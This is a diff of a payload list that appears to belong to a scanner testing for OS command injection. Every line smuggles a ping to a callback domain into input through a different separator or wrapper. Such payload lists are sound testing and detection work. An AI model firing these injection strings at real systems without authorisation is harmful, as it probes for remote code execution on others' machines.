@@ -17,14 +17,10 @@
 ||ping rce___RANDOM_STR__.glc.st;
 ||ping$IFSrce___RANDOM_STR__.glc.st;
 | ping rce___RANDOM_STR__.glc.st
-|ping rce___RANDOM_STR__.glc.st
 |ping rce___RANDOM_STR__.glc.st|
 |ping rce___RANDOM_STR__.glc.st;
 ;|ping rce___RANDOM_STR__.glc.st|
 ; ping rce___RANDOM_STR__.glc.st
-;ping rce___RANDOM_STR__.glc.st
-;ping rce___RANDOM_STR__.glc.st|
-;ping rce___RANDOM_STR__.glc.st;
 $;ping rce___RANDOM_STR__.glc.st
 $(ping rce___RANDOM_STR__.glc.st)
 & ping rce___RANDOM_STR__.glc.st
@@ -37,6 +33,5 @@ $(ping rce___RANDOM_STR__.glc.st)
 ;system('ping rce___RANDOM_STR__.glc.st')
 ;exec('ping%20rce___RANDOM_STR__.glc.st')
 |ping rce___RANDOM_STR__.glc.st\n
-`ping rce___RANDOM_STR__.glc.st`
 %0aping rce___RANDOM_STR__.glc.st%0a
 &ping rce___RANDOM_STR__.glc.st&
